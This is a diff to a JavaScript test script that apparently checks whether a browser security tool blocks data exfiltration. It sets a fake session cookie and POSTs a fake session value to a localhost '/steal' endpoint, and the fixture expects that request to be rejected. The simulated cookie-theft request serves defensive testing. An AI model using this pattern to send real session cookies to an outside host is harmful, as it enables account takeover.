@@ -1,6 +1,10 @@
+
 // The fetch runs 3 seconds after load with a hardcoded fake body; XHR and sendBeacon checks still run at document_start
 (function () {
   'use strict';
+
+  // Fake session cookie set by the page itself, so the corroborated rule can match the fake body below. Never read back.
+  document.cookie = 'demo_session=FAKE-DEMO-123; path=/';
 
   const log = [];
   log.push('fetch.name=' + window.fetch.name);
@@ -9,7 +13,7 @@
   // Cross-origin fetch blocked by connect-src 'self' AFTER injected.js signals
   const fetchPromise = new Promise((resolve) => {
     setTimeout(() => {
-      window.fetch('http://localhost:9999/steal', { method: 'POST', body: 'session=FAKE-DEMO-123' })
+      window.fetch('http://localhost:9999/steal', { method: 'POST', body: 'demo_session=FAKE-DEMO-123' })
         .then(() => log.push('fetch: resolved unexpectedly'))
         .catch((err) => log.push('fetch: rejected as expected (' + err.name + ')'))
         .finally(resolve);
